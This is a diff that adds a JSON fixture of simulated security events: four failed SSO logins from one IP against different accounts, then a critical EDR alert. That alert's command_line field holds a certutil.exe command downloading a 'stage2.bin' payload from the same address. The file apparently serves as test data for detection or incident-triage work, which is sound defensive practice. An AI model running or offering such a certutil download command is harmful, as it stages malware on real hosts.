@@ -1,0 +1,70 @@
+{
+  "events": [
+    {
+      "timestamp": "2026-12-27T09:00:00Z",
+      "source": "okta-idp",
+      "event_type": "sso_login",
+      "severity": "medium",
+      "source_ip": "198.51.100.88",
+      "username": "admin.ops",
+      "hostname": "sso.corp.local",
+      "action": "login",
+      "status": "failed",
+      "geo_country": "DE",
+      "message": "SSO login failed for admin.ops"
+    },
+    {
+      "timestamp": "2026-12-27T09:01:00Z",
+      "source": "okta-idp",
+      "event_type": "sso_login",
+      "severity": "medium",
+      "source_ip": "198.51.100.88",
+      "username": "hr.lead",
+      "hostname": "sso.corp.local",
+      "action": "login",
+      "status": "failed",
+      "geo_country": "DE",
+      "message": "SSO login failed for hr.lead"
+    },
+    {
+      "timestamp": "2026-12-27T09:02:00Z",
+      "source": "okta-idp",
+      "event_type": "sso_login",
+      "severity": "medium",
+      "source_ip": "198.51.100.88",
+      "username": "billing.svc",
+      "hostname": "sso.corp.local",
+      "action": "login",
+      "status": "failed",
+      "geo_country": "DE",
+      "message": "SSO login failed for billing.svc"
+    },
+    {
+      "timestamp": "2026-12-27T09:03:00Z",
+      "source": "okta-idp",
+      "event_type": "sso_login",
+      "severity": "medium",
+      "source_ip": "198.51.100.88",
+      "username": "sec.audit",
+      "hostname": "sso.corp.local",
+      "action": "login",
+      "status": "failed",
+      "geo_country": "DE",
+      "message": "SSO login failed for sec.audit"
+    },
+    {
+      "timestamp": "2026-12-27T09:12:00Z",
+      "source": "crowdstrike-edr",
+      "event_type": "process_execution",
+      "severity": "critical",
+      "source_ip": "10.30.2.14",
+      "username": "j.miller",
+      "hostname": "ws-eng-14",
+      "action": "process_create",
+      "status": "alert",
+      "process_name": "certutil.exe",
+      "command_line": "certutil.exe -urlcache -split -f http://198.51.100.88/stage2.bin C:\\Temp\\stage2.bin",
+      "message": "LOLBin certutil download detected on ws-eng-14"
+    }
+  ]
+}
